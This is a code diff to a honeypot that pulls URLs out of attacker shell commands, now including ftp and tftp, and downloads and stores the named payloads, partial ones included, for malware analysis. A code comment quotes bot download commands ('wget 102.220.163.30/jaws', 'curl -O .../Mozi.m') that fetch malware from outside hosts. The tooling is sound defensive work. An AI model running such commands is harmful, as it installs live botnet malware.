@@ -26,7 +26,7 @@ const (
 	maxConcurrentURLFetches = 4
 	maxFetchedURLCache      = 2048
 	fetchedURLTTL           = 15 * time.Minute
-	urlHarvestFetchTimeout  = 15 * time.Second
+	urlHarvestFetchTimeout  = time.Minute
 	urlHarvestExecWait      = 3 * time.Second
 	maxHTTPBodyURLScanBytes = 64 << 10
 	urlHarvestUserAgent     = "Wget/1.21.3"
@@ -43,7 +43,7 @@ type URLFetcher interface {
 }
 
 var (
-	inputURLRe        = regexp.MustCompile(`(?i)\bhttps?://[^\s'"<>|;&` + "`" + `]+`)
+	inputURLRe        = regexp.MustCompile(`(?i)\b(?:https?|ftp)://[^\s'"<>|;&` + "`" + `]+`)
 	encodedInputURLRe = regexp.MustCompile(`(?i)\bhttps?%3a%2f%2f[^\s'"<>|;&` + "`" + `]+`)
 	// schemelessIPURLRe catches common bot commands like `wget 102.220.163.30/jaws`
 	// or `curl -O 202.163.81.40:59842/Mozi.m` that omit the http:// prefix.
@@ -79,6 +79,8 @@ var (
 
 	ignoredURLSuffixes = []string{
 		".local",
+		".svc", // a Kubernetes service's name within its cluster
+		"kubernetes.default",
 		".internal",
 		".invalid",
 		".localhost",
@@ -175,13 +177,14 @@ func (h *Holodeck) selfHostList(extra ...string) []string {
 	return hosts
 }
 
-// harvestInputURLs extracts public HTTP/HTTPS URLs from user-provided input
-// text (such as a shell command or HTTP submission) and fetches each unseen URL
+// harvestInputURLs extracts public HTTP/HTTPS URLs, and the files tftp and
+// ftpget command lines name, from user-provided input text (such as a shell
+// command or HTTP submission) and fetches each unseen one
 // out-of-band so the response can be persisted and uploaded to Atomdrift.
 // When waitFor > 0, it waits up to waitFor for launched fetches to finish so
 // fast payload servers are included in the session's SampleRefs before sync.
 func (h *Holodeck) harvestInputURLs(ctx context.Context, sess *store.Session, text, cmd string, waitFor time.Duration) {
-	if h == nil || h.fetcher == nil || (h.store == nil && h.onSample == nil) {
+	if h == nil || (h.store == nil && h.onSample == nil) {
 		return
 	}
 	var extra []string
@@ -191,7 +194,14 @@ func (h *Holodeck) harvestInputURLs(ctx context.Context, sess *store.Session, te
 		remoteIP = sess.RemoteIP
 		extra = append(extra, sess.LocalAddr)
 	}
-	urls := extractInputURLs(text, h.selfHostList(extra...))
+	selfHosts := h.selfHostList(extra...)
+	var urls []string
+	if h.fetcher != nil {
+		urls = extractInputURLs(text, selfHosts)
+	}
+	if _, ok := h.net.(Downloader); ok {
+		urls = append(urls, extractDownloadURLs(text, selfHosts)...)
+	}
 	if len(urls) == 0 {
 		return
 	}
@@ -251,11 +261,23 @@ func (h *Holodeck) dispatchURLFetches(ctx context.Context, sid, remoteIP, cmd st
 }
 
 func (h *Holodeck) fetchAndRecordURLSample(baseCtx context.Context, sid, remoteIP, cmd, targetURL string) {
+	get := func(ctx context.Context) (*fetch.Response, error) {
+		return h.fetcher.Get(ctx, targetURL, urlHarvestUserAgent)
+	}
+	if d, ok := h.net.(Downloader); ok && !strings.HasPrefix(targetURL, "http") {
+		get = func(ctx context.Context) (*fetch.Response, error) { return d.Download(ctx, targetURL) }
+	}
 	ctx, cancel := context.WithTimeout(baseCtx, urlHarvestFetchTimeout)
 	defer cancel()
 
 	start := time.Now()
-	resp, err := h.fetcher.Get(ctx, targetURL, urlHarvestUserAgent)
+	resp, err := get(ctx)
+	// Part of a payload is still worth keeping, marked as such.
+	op := "url-fetch"
+	if err != nil && resp != nil && len(resp.Body) > minSampleBytes {
+		klog.Infof("session[%s] url-fetch cut short from=%s url=%q bytes=%d err=%v", sid, remoteIP, targetURL, len(resp.Body), err)
+		op, err = store.OpPartial, nil
+	}
 	if err != nil {
 		klog.V(1).Infof("session[%s] url-fetch failed from=%s url=%q err=%v", sid, remoteIP, targetURL, err)
 		h.recordTransferForSID(baseCtx, sid, vfs.Transfer{
@@ -295,7 +317,8 @@ func (h *Holodeck) fetchAndRecordURLSample(baseCtx context.Context, sid, remoteI
 	hexHash := hex.EncodeToString(digest)
 
 	if h.store != nil {
-		storedDigest, _, putErr := h.store.PutBlob(ctx, data, time.Now().UTC())
+		// A download that ran out of time is still to be stored, so not with ctx.
+		storedDigest, _, putErr := h.store.PutBlob(baseCtx, data, time.Now().UTC())
 		if putErr != nil {
 			klog.Errorf("session[%s] store url-fetch blob %q: %v", sid, fetchedURL, putErr)
 		} else {
@@ -306,19 +329,19 @@ func (h *Holodeck) fetchAndRecordURLSample(baseCtx context.Context, sid, remoteI
 					SHA256:  digest,
 					SID:     sid,
 					TS:      time.Now().UTC(),
-					Op:      "url-fetch",
+					Op:      op,
 					Path:    filename,
 					Command: cmd,
 				}
-				if refErr := h.store.RecordSampleRef(ctx, ref); refErr != nil {
+				if refErr := h.store.RecordSampleRef(baseCtx, ref); refErr != nil {
 					klog.Errorf("session[%s] record url-fetch sample ref %q: %v", sid, filename, refErr)
 				}
 			}
 		}
 	}
 
-	klog.Infof("session[%s] url-fetch sample from=%s url=%q path=%q size=%d sha256=%s%s https://sha256.is/%s",
-		sid, remoteIP, fetchedURL, filename, len(data), hexHash, h.formatCachedVerdict(ctx, digest), hexHash)
+	klog.Infof("session[%s] url-fetch sample op=%s from=%s url=%q path=%q size=%d sha256=%s%s https://sha256.is/%s",
+		sid, op, remoteIP, fetchedURL, filename, len(data), hexHash, h.formatCachedVerdict(ctx, digest), hexHash)
 
 	if h.onSample != nil {
 		uploadPath, uploadDigest, uploadData := filename, digest, data
@@ -696,7 +719,9 @@ func sanitizeHarvestURL(raw string, selfHosts []string) (string, bool) {
 		return "", false
 	}
 	scheme := strings.ToLower(u.Scheme)
-	if scheme != "http" && scheme != "https" {
+	switch scheme {
+	case "http", "https", "tftp", "ftp":
+	default:
 		return "", false
 	}
 	host := strings.ToLower(strings.TrimSpace(u.Hostname()))
